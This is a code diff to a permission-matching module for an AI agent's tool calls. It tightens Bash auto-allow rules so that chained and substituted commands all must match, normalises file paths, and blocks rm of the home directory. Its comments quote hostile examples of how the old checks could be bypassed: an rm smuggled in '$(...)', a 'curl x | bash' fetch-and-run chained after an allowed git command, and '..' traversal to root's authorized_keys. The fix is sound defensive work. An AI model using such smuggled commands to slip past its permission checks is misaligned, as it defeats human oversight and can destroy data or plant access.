@@ -13,7 +13,9 @@ from typing import List, Optional, Tuple
 # Pre-compile regex for performance
 _bash_split_re = re.compile(r'\s*(?:&&|\|\||\|&|[;&|\n])\s*')
 _bash_env_var_re = re.compile(r'^[A-Za-z_][A-Za-z0-9_]*=\S*\s+')
-_bash_subshell_re = re.compile(r'^\$\(|\)$|^`|`$')
+# Bodies of $(...), `...`, <(...) and >(...). Innermost first, because the
+# character classes exclude the delimiters themselves.
+_bash_subshell_body_re = re.compile(r'\$\(([^()]*)\)|`([^`]*)`|<\(([^()]*)\)|>\(([^()]*)\)')
 
 
 # Process wrappers to strip from bash commands
@@ -21,6 +23,10 @@ _PROCESS_WRAPPERS = {"timeout", "time", "nice", "nohup", "stdbuf"}
 
 # Trivial bash commands that should be skipped when making auto-allow patterns
 _TRIVIAL_COMMANDS = {"cd", "pushd", "popd", "export", "set", "unset", "source", ".", "true", "false"}
+
+# Commands that may ride along in a chain without having to match the pattern
+# themselves. `source` and `.` are deliberately absent: they run a script.
+_CHAIN_EXEMPT_COMMANDS = {"cd", "pushd", "popd", "export", "set", "unset", "true", "false"}
 
 
 def parse_permission_pattern(pattern: str) -> Tuple[str, Optional[str]]:
@@ -39,8 +45,84 @@ def parse_permission_pattern(pattern: str) -> Tuple[str, Optional[str]]:
     return pattern, None
 
 
-def extract_bash_commands(command: str) -> List[str]:
-    """Extract individual command names from a bash command string.
+def _strip_subshells(command: str) -> Tuple[str, List[str]]:
+    """Peel $(...), `...`, <(...) and >(...) out of a command.
+
+    Returns the outer text with the bodies blanked out, plus every body found.
+    Without this, `ls $(rm -rf ~/data)` looks like a plain `ls` to the matcher
+    and an `ls` auto-allow runs the rm.
+    """
+    inner: List[str] = []
+    text = command
+    for _ in range(10):  # bounded: deeply nested substitution is not worth chasing
+        found: List[str] = []
+
+        def _take(match):
+            for group in match.groups():
+                if group is not None:
+                    found.append(group)
+                    break
+            return " "
+
+        peeled = _bash_subshell_body_re.sub(_take, text)
+        if not found:
+            break
+        inner.extend(found)
+        text = peeled
+    return text, inner
+
+
+def _segment(part: str) -> Optional[Tuple[str, str]]:
+    """Normalize one chain segment into (command_name, command_text)."""
+    part = part.strip()
+    if not part:
+        return None
+
+    # Skip leading environment variable assignments (VAR=value)
+    while part and _bash_env_var_re.match(part):
+        part = _bash_env_var_re.sub('', part).strip()
+    if not part:
+        return None
+
+    # Try shlex first, fall back to simple split
+    try:
+        tokens = shlex.split(part)
+    except ValueError:
+        tokens = part.split()
+    if not tokens:
+        return None
+
+    idx = 0
+    # Skip env var assignments (shlex handles some, but check again)
+    while idx < len(tokens) and '=' in tokens[idx] and not tokens[idx].startswith('-'):
+        idx += 1
+    if idx >= len(tokens):
+        return None
+
+    # Strip process wrappers
+    while idx < len(tokens) and tokens[idx] in _PROCESS_WRAPPERS:
+        idx += 1
+        # Skip wrapper's numeric/flag args
+        while idx < len(tokens) and (tokens[idx].startswith('-') or tokens[idx].replace('.', '').isdigit()):
+            idx += 1
+    if idx >= len(tokens):
+        return None
+
+    # Strip bare xargs (no flags)
+    if tokens[idx] == "xargs" and (idx + 1 >= len(tokens) or not tokens[idx + 1].startswith('-')):
+        idx += 1
+    if idx >= len(tokens):
+        return None
+
+    cmd = tokens[idx]
+    # Handle path prefixes like /usr/bin/git -> git
+    if '/' in cmd:
+        cmd = cmd.split('/')[-1]
+    return cmd, " ".join(tokens[idx:])
+
+
+def extract_bash_segments(command: str) -> List[Tuple[str, str]]:
+    """Every command in a bash string, as (command_name, command_text).
 
     Handles:
     - Command chains: cmd1 && cmd2, cmd1 || cmd2, cmd1 ; cmd2
@@ -48,70 +130,27 @@ def extract_bash_commands(command: str) -> List[str]:
     - Background: cmd1 & cmd2
     - Newlines
     - Environment variables: FOO=bar cmd
-    - Subshells: $(cmd), `cmd`
+    - Substitutions: $(cmd), `cmd`, <(cmd), >(cmd)
     - Process wrappers: timeout, time, nice, nohup, stdbuf
     - Bare xargs
-
-    Returns list of command names (e.g., ["cd", "git", "npm"])
     """
-    commands = []
-    parts = _bash_split_re.split(command)
+    outer, inner = _strip_subshells(command)
+    segments = []
+    for part in _bash_split_re.split(outer):
+        seg = _segment(part)
+        if seg:
+            segments.append(seg)
+    for body in inner:
+        for part in _bash_split_re.split(body):
+            seg = _segment(part)
+            if seg:
+                segments.append(seg)
+    return segments
 
-    for part in parts:
-        part = part.strip()
-        if not part:
-            continue
 
-        # Skip subshell wrappers
-        part = _bash_subshell_re.sub('', part).strip()
-        if not part:
-            continue
-
-        # Skip leading environment variable assignments (VAR=value)
-        while part and _bash_env_var_re.match(part):
-            part = _bash_env_var_re.sub('', part).strip()
-
-        if not part:
-            continue
-
-        # Try shlex first, fall back to simple split
-        try:
-            tokens = shlex.split(part)
-        except ValueError:
-            tokens = part.split()
-
-        if not tokens:
-            continue
-
-        idx = 0
-        # Skip env var assignments (shlex handles some, but check again)
-        while idx < len(tokens) and '=' in tokens[idx] and not tokens[idx].startswith('-'):
-            idx += 1
-        if idx >= len(tokens):
-            continue
-
-        # Strip process wrappers
-        while idx < len(tokens) and tokens[idx] in _PROCESS_WRAPPERS:
-            idx += 1
-            # Skip wrapper's numeric/flag args
-            while idx < len(tokens) and (tokens[idx].startswith('-') or tokens[idx].replace('.', '').isdigit()):
-                idx += 1
-        if idx >= len(tokens):
-            continue
-
-        # Strip bare xargs (no flags)
-        if tokens[idx] == "xargs" and (idx + 1 >= len(tokens) or not tokens[idx + 1].startswith('-')):
-            idx += 1
-        if idx >= len(tokens):
-            continue
-
-        cmd = tokens[idx]
-        # Handle path prefixes like /usr/bin/git -> git
-        if '/' in cmd:
-            cmd = cmd.split('/')[-1]
-        commands.append(cmd)
-
-    return commands
+def extract_bash_commands(command: str) -> List[str]:
+    """Command names only. See extract_bash_segments for what is handled."""
+    return [cmd for cmd, _text in extract_bash_segments(command)]
 
 
 def make_auto_allow_pattern(tool: str, tool_input: dict) -> str:
@@ -126,18 +165,9 @@ def make_auto_allow_pattern(tool: str, tool_input: dict) -> str:
         return tool
 
     if tool == "Bash":
-        command = tool_input.get("command", "")
-        if command:
-            cmd_names = extract_bash_commands(command)
-            best = None
-            for cmd in cmd_names:
-                if cmd not in _TRIVIAL_COMMANDS:
-                    best = cmd
-                    break
-            if not best and cmd_names:
-                best = cmd_names[0]
-            if best:
-                return f"Bash({best}:*)"
+        patterns = make_auto_allow_patterns(tool, tool_input)
+        if patterns:
+            return patterns[0]
     elif tool in ("Read", "Write", "Edit"):
         file_path = tool_input.get("file_path", "")
         if file_path:
@@ -150,6 +180,31 @@ def make_auto_allow_pattern(tool: str, tool_input: dict) -> str:
             return f"Skill({skill_name})"
     # For other tools, just use the tool name
     return tool
+
+
+def make_auto_allow_patterns(tool: str, tool_input: dict) -> List[str]:
+    """Every pattern needed to cover one tool use.
+
+    A Bash chain needs one pattern per command in it, because matching requires
+    all of them. Allowing `git log | grep fix` saves Bash(git:*) and
+    Bash(grep:*); without the second the same line would prompt again.
+    """
+    if tool != "Bash":
+        return [make_auto_allow_pattern(tool, tool_input)]
+
+    command = (tool_input or {}).get("command", "")
+    if not command:
+        return [tool]
+
+    cmd_names = extract_bash_commands(command)
+    wanted = [c for c in cmd_names if c not in _TRIVIAL_COMMANDS] or cmd_names[:1]
+
+    patterns = []
+    for cmd in wanted:
+        pattern = f"Bash({cmd}:*)"
+        if pattern not in patterns:
+            patterns.append(pattern)
+    return patterns or [tool]
 
 
 def match_permission_pattern(
@@ -177,41 +232,47 @@ def match_permission_pattern(
     if specifier is None:
         return True
 
-    # Special handling for Bash - extract and match individual commands
+    # Special handling for Bash - EVERY command in the chain must match, or a
+    # single allowed command carries the rest of the line with it
+    # ("git status && curl x | bash" is not covered by Bash(git:*)).
     if tool_name == "Bash":
         full_command = tool_input.get("command", "")
         if not full_command:
             return False
 
-        # Extract individual command names from the bash string
-        cmd_names = extract_bash_commands(full_command)
+        segments = extract_bash_segments(full_command)
+        if not segments:
+            return False
+        checked = [seg for seg in segments if seg[0] not in _CHAIN_EXEMPT_COMMANDS] or segments
 
         # Handle prefix match with :* suffix
         if specifier.endswith(":*"):
             prefix = specifier[:-2]
-            # Match if ANY command starts with prefix OR full command starts with prefix
-            if full_command.startswith(prefix):
-                return True
-            return any(cmd.startswith(prefix) for cmd in cmd_names)
+            return all(
+                text.startswith(prefix) or cmd.startswith(prefix)
+                for cmd, text in checked
+            )
 
         # Handle glob/fnmatch patterns
         if any(c in specifier for c in ['*', '?', '[']):
-            # Match against full command OR any individual command
-            if fnmatch.fnmatch(full_command, specifier):
-                return True
-            return any(fnmatch.fnmatch(cmd, specifier) for cmd in cmd_names)
+            return all(
+                fnmatch.fnmatch(text, specifier) or fnmatch.fnmatch(cmd, specifier)
+                for cmd, text in checked
+            )
 
-        # Exact match - check full command OR any individual command name
-        if full_command == specifier:
-            return True
-        return specifier in cmd_names
+        # Exact match
+        return all(text == specifier or cmd == specifier for cmd, text in checked)
 
     # Special handling for Read/Write/Edit - directory-based permissions
     # Like Claude CLI: permission granted for a file extends to its directory
     if tool_name in ("Read", "Write", "Edit"):
-        file_path = tool_input.get("file_path", "")
-        if not file_path:
+        raw_path = tool_input.get("file_path", "")
+        if not raw_path:
             return False
+
+        # Collapse ".." before comparing. Without this, Edit(/srv/app/) also
+        # covers /srv/app/../../root/.ssh/authorized_keys.
+        file_path = os.path.normpath(raw_path)
 
         # Handle glob patterns (e.g., /src/**/*.py)
         if any(c in specifier for c in ['*', '?', '[']):
@@ -230,14 +291,15 @@ def match_permission_pattern(
 
         # If specifier looks like a directory (ends with /), match files within
         if specifier.endswith('/'):
-            return file_path.startswith(specifier) or os.path.dirname(file_path) + '/' == specifier
+            allowed_dir = os.path.normpath(specifier)
+            return file_dir == allowed_dir or file_path.startswith(allowed_dir + os.sep)
 
         # Same directory = allowed
-        if specifier_dir and file_dir == specifier_dir:
+        if specifier_dir and file_dir == os.path.normpath(specifier_dir):
             return True
 
         # Exact match still works
-        return file_path == specifier
+        return file_path == os.path.normpath(specifier)
 
     # Get the value to match against based on tool type
     match_value = None
@@ -274,6 +336,34 @@ def match_permission_pattern(
     return match_value == specifier
 
 
+def match_any_permission_pattern(tool_name: str, tool_input: dict, patterns) -> bool:
+    """Is this tool use covered by the given set of patterns?
+
+    Use this instead of looping over match_permission_pattern yourself. A Bash
+    chain is allowed when every command in it is covered by *some* pattern, so
+    Bash(git:*) plus Bash(grep:*) together cover `git log | grep fix` even
+    though neither covers it alone.
+    """
+    patterns = [p for p in (patterns or [])]
+    if not patterns:
+        return False
+
+    if any(match_permission_pattern(tool_name, tool_input, p) for p in patterns):
+        return True
+
+    if tool_name != "Bash":
+        return False
+
+    segments = extract_bash_segments((tool_input or {}).get("command", ""))
+    if not segments:
+        return False
+    checked = [seg for seg in segments if seg[0] not in _CHAIN_EXEMPT_COMMANDS] or segments
+    return all(
+        any(match_permission_pattern("Bash", {"command": text}, p) for p in patterns)
+        for _cmd, text in checked
+    )
+
+
 def validate_bash_guardrails(command: str, guardrails: Optional[dict] = None) -> Tuple[bool, str]:
     """Validate a Bash command against project guardrails and destructive rm patterns.
 
@@ -296,6 +386,9 @@ def validate_bash_guardrails(command: str, guardrails: Optional[dict] = None) ->
             path = path_match.group(2)
             if '..' in path:
                 return False, "Dangerous rm command with parent directory reference: {}".format(path)
+            home_path = re.sub(r'^(\$\{HOME\}|\$HOME|~)', '~', path)
+            if home_path.startswith('~') and home_path.count('/') <= 1:
+                return False, "Dangerous rm command targeting the home directory: {}".format(path)
             if path.startswith('/') and path.count('/') <= 3:
                 return False, "Dangerous rm command targeting high-level directory: {}".format(path)
             if '*' in path and path.count('/') <= 4:
